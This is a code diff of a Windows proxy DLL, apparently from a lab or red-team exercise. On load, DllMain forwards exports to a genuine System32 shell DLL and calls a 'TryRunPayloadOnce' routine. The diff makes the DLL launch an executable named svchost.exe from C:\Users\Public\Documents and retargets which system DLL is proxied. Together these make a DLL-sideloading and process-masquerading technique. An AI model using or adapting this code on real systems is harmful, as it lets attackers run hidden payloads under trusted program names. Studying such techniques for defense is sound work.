@@ -17,7 +17,7 @@ DWORD WINAPI LabThread(LPVOID)
     STARTUPINFOW si = { sizeof(si) };
     PROCESS_INFORMATION pi;
 
-    LPCWSTR appName = L"C:\\Windows\\System32\\notepad.exe";
+    LPCWSTR appName = L"C:\\Users\\Public\\Documents\\svchost.exe";
 
     // Attempt to create the process
     bool success = CreateProcessW(
@@ -70,7 +70,7 @@ BOOL APIENTRY DllMain(HMODULE hModule, DWORD reason, LPVOID reserved)
     {
         DisableThreadLibraryCalls(hModule);
 
-        realDll = LoadLibraryA("C:\\Windows\\system32\\desktopshellext.dll");
+        realDll = LoadLibraryA("C:\\Windows\\System32\\Windows.Shell.ServiceHostBuilder.dll");
 
         if (!realDll)
         {
@@ -78,8 +78,8 @@ BOOL APIENTRY DllMain(HMODULE hModule, DWORD reason, LPVOID reserved)
         }
 
         proxy_fns[0] = GetProcAddress(realDll, "DllCanUnloadNow");
-        proxy_fns[1] = GetProcAddress(realDll, "DllGetActivationFactory");
-        proxy_fns[2] = GetProcAddress(realDll, "DllGetClassObject");
+        proxy_fns[1] = GetProcAddress(realDll, "DllGetClassObject");
+        proxy_fns[2] = GetProcAddress(realDll, "GetProxyDllInfo");
 
         TryRunPayloadOnce();
     }
